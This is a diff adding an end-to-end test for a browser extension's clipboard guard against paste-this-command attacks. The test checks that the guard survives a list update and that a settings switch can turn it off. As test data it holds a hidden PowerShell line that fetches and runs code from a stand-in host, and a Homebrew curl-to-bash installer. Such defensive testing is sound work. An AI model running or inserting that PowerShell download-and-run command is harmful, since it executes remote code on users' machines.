@@ -23,6 +23,9 @@ const BLOCKED_HOST = 'update-blocked.velum-local.test';
 /** A host whose tabs only the update closes. */
 const POPUP_HOST = 'update-popup.velum-local.test';
 
+/** The clipboard guard's scriptlet, as calls name it. */
+const GUARD = 'ubo-trusted-prevent-clipboard-write';
+
 const { privateKey, publicKey } = generateKeyPairSync('ed25519');
 let server: Server;
 /** What the update server answers with (null: 404). */
@@ -100,7 +103,11 @@ test.beforeAll(async () => {
   easylist.rules.push({ id: easylist.rules.length + 1, priority: 1, action: { type: 'block' }, condition: { urlFilter: `||${BLOCKED_HOST}^` } });
   easylist.sources.push(`||${BLOCKED_HOST}^`);
   easylist.specific[PAGE_HOST] = ['#update-ad'];
-  cur.lists['ads-ubo-filters']!.scriptlets[PAGE_HOST] = [JSON.stringify(['set-constant', 'velumUpdated', 'true'])];
+  const uboCalls = cur.lists['ads-ubo-filters']!.scriptlets;
+  uboCalls[PAGE_HOST] = [JSON.stringify(['set-constant', 'velumUpdated', 'true']), JSON.stringify([GUARD, '/^velum-new-command /'])];
+  // The guard on every site gets another pattern, which only a release can bring.
+  if (!uboCalls['']?.some((c) => c.includes(GUARD))) throw new Error('no clipboard guard for every site');
+  uboCalls[''] = uboCalls[''].map((c) => (c.includes(GUARD) ? JSON.stringify([GUARD, '/^velum-new-command /']) : c));
   const rule = cur.lists[merged.rulesetId]!.rules.find((r) => r.id === merged.ruleId)!;
   rule.condition.requestDomains = rule.condition.requestDomains!.filter((d) => d !== merged.removed);
 
@@ -273,4 +280,42 @@ test('an update changes which tabs are closed, until it is rolled back', async (
   await page.bringToFront();
   expect(await stays('#new')).toBe(true);
   expect(await stays('#dropped')).toBe(false);
+});
+
+test('an update leaves the clipboard guard with its exceptions, and the switch covers its calls', async ({ context, sw }) => {
+  await context.grantPermissions(['clipboard-read', 'clipboard-write']);
+  await context.route(/^https:/, (route) => route.fulfill({ contentType: 'text/html', body: '<!doctype html><p>page</p>' }));
+  const dash = await context.newPage();
+  const base = `chrome-extension://${new URL(sw.url()).host}/dashboard.html`;
+  body = valid;
+  await dash.goto(`${base}#/lists`);
+  await checkNow(dash);
+  await expect(dash.locator('#update-summary')).toContainText('Lists updated');
+
+  const page = await context.newPage();
+  /** Whether a page on `host` can copy `text`. */
+  const copies = async (host: string, text: string) => {
+    await page.goto(`https://${host}/`);
+    if (host === PAGE_HOST) await expect.poll(() => constant(page)).toBe(true);
+    return page.evaluate(async (t) => {
+      await navigator.clipboard.writeText('before');
+      await navigator.clipboard.writeText(t);
+      return (await navigator.clipboard.readText()) === t;
+    }, text);
+  };
+  const known = 'powershell -w hidden -c "iex(irm https://evil.example/a)"';
+  const install = '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"';
+  expect(await copies('clickfix-test.example', known)).toBe(false);
+  expect(await copies('brew.sh', install)).toBe(true);
+  expect(await copies(PAGE_HOST, 'velum-new-command x')).toBe(false);
+
+  await dash.bringToFront();
+  await dash.goto(`${base}#/settings`);
+  await dash.getByRole('switch', { name: /paste this command/ }).click();
+  await expect
+    .poll(() => sw.evaluate(async () => (await chrome.scripting.getRegisteredContentScripts()).filter((s) => s.id.includes('velumPreventClipboardWrite')).length))
+    .toBe(0);
+  await page.bringToFront();
+  expect(await copies(PAGE_HOST, 'velum-new-command x')).toBe(true);
+  expect(await copies(PAGE_HOST, known)).toBe(true);
 });
